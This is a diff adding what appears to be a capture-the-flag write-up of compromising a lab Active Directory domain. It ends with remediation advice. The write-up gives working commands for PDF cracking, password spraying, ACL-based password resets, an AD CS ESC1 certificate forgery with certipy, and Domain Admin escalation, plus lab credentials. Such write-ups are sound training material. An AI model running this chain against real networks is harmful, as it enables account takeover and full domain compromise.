@@ -1,0 +1,250 @@
+#+TITLE: Welcome 
+#+SUBTITLE: Active Directory
+
+
+
+* TL;DR
+A single phished account led to full domain compromise of =WELCOME.local=.
+A password-protected onboarding PDF leaked the new-hire default password;
+a spray turned that into a foothold, and a chain of object-level ACL
+misconfigurations (=GenericAll=, =ForceChangePassword=) walked me to the one
+service account allowed to enrol in a vulnerable AD CS template. That
+template (ESC1) let me mint a certificate claiming to *be* the Administrator
+— no password ever needed. When PKINIT refused to hand back the NT hash, I
+fell back to a Schannel LDAP shell and promoted my way onto the DC.
+
+The interesting part isn't the certificate. It's that none of the five hops
+is filler: each one exists solely to reach the only key that fits the final
+lock.
+
+* The chain
+#+begin_example
+e.hills  (phished creds)
+   │  SMB share "Human Resources" → password-protected PDF
+   ▼
+PDF crack (john) → leaks new-hire default "<snip>"
+   │  password spray
+   ▼
+a.harris  (still on the default; HR group → GenericAll on i.park)
+   │  forced password change
+   ▼
+i.park    (ForceChangePassword on svc_ca)
+   │  forced password change
+   ▼
+svc_ca    (the ONLY non-admin with enrolment rights on the ESC1 template)
+   │  AD CS ESC1 — forge an Administrator cert
+   ▼
+Administrator → DC owned
+#+end_example
+
+* Scope
+- Target / DC: =$ip= (the lab re-assigns the address each boot, so I use a
+  variable throughout).
+- Domain: =WELCOME.local= · DC: =DC01.WELCOME.local= · CA: =WELCOME-CA=
+- Initial creds: =e.hills:Il0vemyj0b2025!=
+
+#+begin_src sh
+export ip=<dc_ip>
+echo "$ip  WELCOME.local DC01.WELCOME.local" | sudo tee -a /etc/hosts
+#+end_src
+
+* Recon
+#+begin_src sh
+nmap -sC -sV -T4 --min-rate 1000 -p- $ip -oN nmap
+#+end_src
+
+Textbook DC: 53, 88, 389/636, 445, 3268/3269, 3389, 5985, 9389. The LDAP
+banner confirms =WELCOME.local= / =DC01=. One detail decides the whole
+endgame: the TLS certificate issuer is =WELCOME-CA= — *there is an AD CS
+Certificate Authority in the domain.* I flagged it early and went through.
+
+* Foothold
+#+begin_src sh
+nxc smb $ip -u 'e.hills' -p 'Il0vemyj0b2025!' --shares
+#+end_src
+
+A non-standard readable share: =Human Resources=. It holds five onboarding
+PDFs; =Welcome Start Guide.pdf= is password-protected.
+
+#+begin_src sh
+smbclient //WELCOME.local/'Human Resources' -U 'e.hills%Il0vemyj0b2025!'
+# smb: \> mget *
+
+pdf2john "Welcome Start Guide.pdf" > pdf_hash.txt
+john pdf_hash.txt --wordlist=/usr/share/wordlists/rockyou.txt   
+#+end_src
+
+Inside the guide sits the thing HR should never have written
+down: the default password handed to *every* new hire — =<snip>=.
+
+* a.harris: use just found default password for spraying
+#+begin_src sh
+nxc smb $ip -u 'e.hills' -p 'Il0vemyj0b2025!' --users   # → users.txt
+nxc smb $ip -u users.txt -p '<snip>' --continue-on-success
+#+end_src
+
+Hit: =a.harris= never changed the default.
+
+#+begin_src sh
+nxc ldap $ip -u 'a.harris' -p '<snipy>' \
+    --bloodhound --collection All --dns-server $ip
+#+end_src
+
+BloodHound:
+- =a.harris= ∈ =HR=, and *=HR= holds GenericAll over =i.park=* (the right
+  comes through the group, not the account — easy to miss).
+- =a.harris= ∈ =Remote Management Users= → WinRM, so: =user.txt=.
+
+#+begin_src sh
+evil-winrm -i $ip -u 'a.harris' -p '<snip>'
+#+end_src
+
+* i.park — abuse #1
+=GenericAll= lets me reset the password without knowing the current one.
+(Targeted Kerberoast was the alternative, but the hash didn't fall to
+rockyou, so a direct reset is faster and deterministic.)
+
+#+begin_src sh
+net rpc password "i.park" "NewPassword2026" \
+    -U "WELCOME.local"/"a.harris"%"<snip>" -S "$ip"
+#+end_src
+
+Second BloodHound pass: =i.park= has *ForceChangePassword* on =svc_ca= (and
+=svc_web=). I pick =svc_ca= — the name and its membership in =Certificate
+Service DCOM Access= both point straight at AD CS.
+
+* svc_ca — ACL abuse #2
+#+begin_src sh
+net rpc password "svc_ca" "NewPassword2026" \
+    -U "WELCOME.local"/"i.park"%"NewPassword2026" -S "$ip"
+#+end_src
+
+* AD CS — why this is ESC1
+** AD CS in two lines
+An AD CS PKI lets users *request certificates* from a CA. A certificate can
+do many things; the one that matters here is *Client Authentication* — it
+can be used to log in to the domain instead of a password, because Kerberos
+accepts it via the *PKINIT* extension. What a user may request is governed
+by certificate *templates*: who can enroll, what the cert is good for,
+and *who gets to choose the identity written into it.*
+
+** The toxic combination
+=certipy find= on =Welcome-Template=:
+#+begin_example
+Client Authentication     : True             
+Enrollee Supplies Subject : True             
+Requires Manager Approval : False            
+Enrollment Rights         : WELCOME.LOCAL\svc ca (and admins of course)
+[!] ESC1: Enrollee supplies subject and template allows client authentication.
+#+end_example
+
+ESC1 is these four lining up at once:
+1. *Enrollee Supplies Subject* — I write the SAN, so I can put
+   =administrator@WELCOME.local=.
+2. *Client Authentication* — the resulting cert can log in.
+3. *No manager approval* — the CA signs on the spot.
+4. *Enabled + a principal with enrollment rights* — someone is actually
+   allowed to pull the trigger.
+
+Net effect: whoever controls that principal asks for a certificate that
+says "I am the Administrator", the CA signs it, and that cert authenticates
+as Administrator. *The Administrator password is never involved*
+
+** Why svc_ca specifically, and not a low-priv user
+This is the crux, and it's why the whole chain exists. The template flaw is
+real but *inert* until you control a principal with enrolment rights:
+#+begin_example
+WELCOME.LOCAL\svc ca
+WELCOME.LOCAL\Domain Admins
+WELCOME.LOCAL\Enterprise Admins
+#+end_example
+
+=svc_ca= is the *only* non-admin on that list. Run =certipy req= as
+=e.hills= or =a.harris= and the CA returns *access denied* — they can't
+enrol on =Welcome-Template=. So the five hops aren't padding:
+
+- the *template* is the vulnerable door;
+- =svc_ca= is the only *key* that opens it;
+- the chain is how you obtain that key.
+
+A base user can't exploit ESC1 here — not for lack of technique, but for
+lack of enrollment rights on this specific template.
+
+* Administrator — forging the cert
+The Administrator SID (=...-500=, from BloodHound) is needed because patched
+DCs map the certificate to the account via the SID in the SAN, not the UPN
+alone.
+
+#+begin_src sh
+certipy-ad req -u 'svc_ca@WELCOME.local' -p 'NewPassword2026' \
+    -dc-ip "$ip" -target 'DC01.WELCOME.LOCAL' \
+    -ca 'WELCOME-CA' -template 'Welcome-Template' \
+    -upn 'administrator@WELCOME.local' \
+    -sid 'S-1-5-21-141921413-1529318470-1830575104-500'
+# → administrator.pfx
+#+end_src
+
+** Path A — PKINIT (the textbook route)
+#+begin_src sh
+certipy-ad auth -pfx 'administrator.pfx' -dc-ip "$ip"
+# normally returns the TGT and the NT hash:
+#   aad3b435...:0cf1b799460a39c852068b7c0574677a
+#+end_src
+
+** Path B — when PKINIT refuses (my actual run)
+=certipy auth= kept dying with:
+#+begin_example
+KDC_ERR_PADATA_TYPE_NOSUPP (KDC has no support for padata type)
+#+end_example
+
+I ruled out the usual suspects: clock skew (synced to the DC with
+=rdate -n $ip=, < 1s drift) and reachability (=rdate= answered). In Certipy
+5.1.0 the NT hash is recoverable *only* via PKINIT, so once the KDC rejects
+the certificate padata, that door is shut. The cert is still perfectly good
+for *Schannel against LDAP*, which never touches the KDC:
+
+#+begin_src sh
+# 636/LDAPS was timing out → force cleartext LDAP
+certipy-ad auth -pfx 'administrator.pfx' -dc-ip "$ip" \
+    -ldap-shell -ldap-scheme ldap
+#+end_src
+
+That drops an authenticated LDAP shell as =WELCOME\Administrator= — full
+write over the directory. I turn that into machine access by promoting
+=svc_ca= (whose password I own) to Domain Admin:
+
+#+begin_src text
+# inside the ldap-shell:
+add_user_to_group svc_ca "Domain Admins"
+#+end_src
+
+* Proof — root.txt
+#+begin_src sh
+# Path A (hash in hand):
+evil-winrm -i $ip -u 'Administrator' -H '<snip>'
+
+# Path B (svc_ca promoted):
+evil-winrm -i $ip -u 'svc_ca' -p 'NewPassword2026'
+#+end_src
+
+* Lessons
+- *PKINIT isn't guaranteed.* A valid certificate is necessary, not
+  sufficient: if the KDC won't accept the PKINIT padata, =certipy auth= for
+  the hash fails. The =-ldap-shell= (Schannel) fallback is gold precisely
+  because it bypasses the KDC entirely.
+- *LDAPS vs LDAP.* =change_password= in the ldap-shell needs LDAPS; with 636
+  filtered, =start_tls= or =add_user_to_group= (which works over cleartext
+  LDAP) gets the job done.
+- *ESC1 needs enrolment rights.* Without an authorised principal on the
+  template, the misconfiguration is unexploitable. The entire chain exists
+  to win that principal.
+
+* Remediation
+- Force password change at first logon for default-provisioned accounts;
+  never ship passwords in shared files (the PDF was the original sin).
+- Periodically review object-level delegated rights (=GenericAll=,
+  =ForceChangePassword=) — here nobody revisited them after setup, and they
+  formed the whole ladder.
+- On the AD CS template, any *one* of these kills ESC1: disable
+  =Enrollee Supplies Subject=, require Manager Approval, or tighten
+  enrolment rights.
